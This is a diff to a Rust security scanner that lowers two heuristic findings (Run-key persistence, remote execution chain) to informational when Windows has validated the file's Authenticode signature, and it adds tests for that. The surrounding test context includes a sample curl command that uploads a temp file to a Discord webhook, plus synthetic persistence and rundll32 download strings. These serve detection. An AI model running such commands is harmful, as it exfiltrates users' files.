@@ -630,15 +630,25 @@ pub fn analyze_dependencies(
         script_files_scanned += 1;
         let hits = detect_behavior_rules(&hay);
         let sha = scanners::sha256_bytes(&raw);
+        let signature = signatures
+            .and_then(|s| s.get(&p.to_string_lossy().to_string()))
+            .map(String::as_str);
         for h in hits {
             let key = (h.rule.to_string(), p.to_string_lossy().into_owned());
             if seen_findings.insert(key) {
+                let (severity, signature_context) =
+                    signed_installer_rule_severity(h.rule, signature, h.severity);
+                let detail = if signature_context {
+                    format!("{} A assinatura Authenticode foi validada pelo Windows; o sinal permanece visível como informativo e não eleva sozinho o veredito.", h.detail)
+                } else {
+                    h.detail.clone()
+                };
                 let mut f = Finding::new(
                     "ativacao",
-                    h.severity,
+                    severity,
                     h.rule,
                     h.title,
-                    format!("{} Arquivo: {}", h.detail, rel),
+                    format!("{} Arquivo: {}", detail, rel),
                     Some(p),
                 );
                 f.hash = Some(sha.clone());
@@ -742,6 +752,22 @@ pub struct RuleHit {
     pub severity: Severity,
     pub title: &'static str,
     pub detail: String,
+}
+
+/// Reduz somente heurísticas genéricas quando o Windows validou a cadeia
+/// Authenticode do PE. A evidência continua visível no relatório.
+fn signed_installer_rule_severity(
+    rule: &str,
+    signature: Option<&str>,
+    base: Severity,
+) -> (Severity, bool) {
+    let contextual =
+        signature == Some("Valid") && matches!(rule, "persist_runkey" | "remote_exec_chain");
+    if contextual {
+        (Severity::Info, true)
+    } else {
+        (base, false)
+    }
 }
 
 fn has_any(text: &str, needles: &[&str]) -> bool {
@@ -1889,6 +1915,83 @@ curl -F file=@%TEMP%\ld https://discord.com/api/webhooks/123/abc
     }
 
     #[test]
+    fn signed_installer_strings_remain_visible_but_do_not_raise_verdict_alone() {
+        let root = tmp("signed-installer-context");
+        let installer = root.join("dxwebsetup.exe");
+        let mut bytes = synthetic_pe64(&["KERNEL32.dll"]);
+        bytes.extend_from_slice(
+            b"CurrentVersion\\Run rundll32.exe https://download.example/setup.cab",
+        );
+        std::fs::write(&installer, bytes).unwrap();
+
+        let signed: HashMap<String, String> =
+            [(installer.to_string_lossy().to_string(), "Valid".into())]
+                .into_iter()
+                .collect();
+        let signed_report =
+            analyze_dependencies(&root, Some(&signed), None, &mut |_, _, _| {}).unwrap();
+        for rule in ["persist_runkey", "remote_exec_chain"] {
+            let finding = signed_report
+                .findings
+                .iter()
+                .find(|f| f.rule == rule)
+                .unwrap();
+            assert_eq!(finding.severity, Severity::Info);
+            assert!(finding.detail.contains("validada pelo Windows"));
+        }
+        assert_eq!(
+            scanners::compute_verdict(
+                &signed_report.findings,
+                true,
+                false,
+                false,
+                false,
+                0,
+                0,
+                0,
+                0,
+                0
+            )
+            .0,
+            scanners::Verdict::Limpo
+        );
+
+        for status in [None, Some("HashMismatch")] {
+            let unsigned: HashMap<String, String> = status
+                .map(|value| {
+                    [(installer.to_string_lossy().to_string(), value.to_string())]
+                        .into_iter()
+                        .collect()
+                })
+                .unwrap_or_default();
+            let report =
+                analyze_dependencies(&root, Some(&unsigned), None, &mut |_, _, _| {}).unwrap();
+            for rule in ["persist_runkey", "remote_exec_chain"] {
+                let finding = report.findings.iter().find(|f| f.rule == rule).unwrap();
+                assert_eq!(finding.severity, Severity::High);
+                assert!(!finding.detail.contains("validada pelo Windows"));
+            }
+            assert_eq!(
+                scanners::compute_verdict(
+                    &report.findings,
+                    true,
+                    false,
+                    false,
+                    false,
+                    0,
+                    0,
+                    0,
+                    0,
+                    0
+                )
+                .0,
+                scanners::Verdict::Suspeito
+            );
+        }
+        let _ = std::fs::remove_dir_all(&root);
+    }
+
+    #[test]
     fn behavior_rules_do_not_flag_benign_text() {
         let hits = detect_behavior_rules(
             "Este e um texto qualquer sobre jogos e futebol. Visite https://exemplo.com para mais.",
@@ -1903,6 +2006,27 @@ curl -F file=@%TEMP%\ld https://discord.com/api/webhooks/123/abc
             vec!["8.8.8.8"]
         );
         assert!(first_raw_ip_url("baixe http://45.33.32.156/x.bin agora").is_some());
+    }
+
+    #[test]
+    fn signed_installer_context_does_not_hide_or_weaken_strong_rules() {
+        for rule in ["persist_runkey", "remote_exec_chain"] {
+            let (severity, contextual) =
+                signed_installer_rule_severity(rule, Some("Valid"), Severity::High);
+            assert_eq!(severity, Severity::Info);
+            assert!(contextual);
+            let (severity, contextual) =
+                signed_installer_rule_severity(rule, Some("HashMismatch"), Severity::High);
+            assert_eq!(severity, Severity::High);
+            assert!(!contextual);
+            let (severity, contextual) = signed_installer_rule_severity(rule, None, Severity::High);
+            assert_eq!(severity, Severity::High);
+            assert!(!contextual);
+        }
+        assert_eq!(
+            signed_installer_rule_severity("powershell_encoded", Some("Valid"), Severity::High),
+            (Severity::High, false)
+        );
     }
 
     #[test]
